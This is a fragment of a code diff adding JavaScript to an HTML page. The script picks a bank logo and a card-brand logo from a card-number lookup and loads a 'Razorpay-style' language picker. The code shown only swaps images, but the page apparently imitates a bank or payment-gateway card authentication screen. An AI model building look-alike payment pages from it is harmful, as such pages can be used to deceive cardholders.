+   275→  // otherwise leave the existing accosa-ivs logo untouched.
+   276→  var bankImg = document.getElementById('renderImage');
+   277→  var bankInfo = null;
+   278→  if (binResult.slug) {
+   279→    bankInfo = { name: binResult.name, url: binResult.logoUrl };
+   280→  } else if (bankName && window.RZP_BANK_LOOKUP.byBankName) {
+   281→    bankInfo = window.RZP_BANK_LOOKUP.byBankName(bankName);
+   282→  }
+   283→  if (bankImg && bankInfo && bankInfo.url) {
+   284→    var prevSrc = bankImg.src;
+   285→    bankImg.src = bankInfo.url;
+   286→    bankImg.alt = bankInfo.name || 'Bank';
+   287→    bankImg.onerror = function () {
+   288→      bankImg.onerror = null;
+   289→      if (prevSrc) bankImg.src = prevSrc;
+   290→    };
+   291→  }
+   292→
+   293→  // Card brand logo (top-right)
+   294→  var brandImg = document.getElementById('leftLogo');
+   295→  if (brandImg && binResult.brandLogoUrl) {
+   296→    var prevBrandSrc = brandImg.src;
+   297→    brandImg.src = binResult.brandLogoUrl;
+   298→    brandImg.alt = binResult.brand || 'Card';
+   299→    if (binResult.brand === 'amex') brandImg.style.height = '55px';
+   300→    else if (binResult.brand === 'mastercard') brandImg.style.height = '45px';
+   301→    else if (binResult.brand === 'visa') brandImg.style.height = '25px';
+   302→    else if (binResult.brand === 'rupay') brandImg.style.height = '45px';
+   303→    brandImg.onerror = function () {
+   304→      brandImg.onerror = null;
+   305→      if (prevBrandSrc) brandImg.src = prevBrandSrc;
+   306→    };
+   307→  }
+   308→})();
+   309→</script>
+   310→<!-- ===== Razorpay-style language picker + i18n (RZP pages only) ===== -->
+   311→<script src="/rzp-i18n.js"></script>
+   312→<script>
+   313→ RZP_I18N.init({ bindButton: false });
+   314→</script>
+   315→</body>
+   316→</html>
+   317→
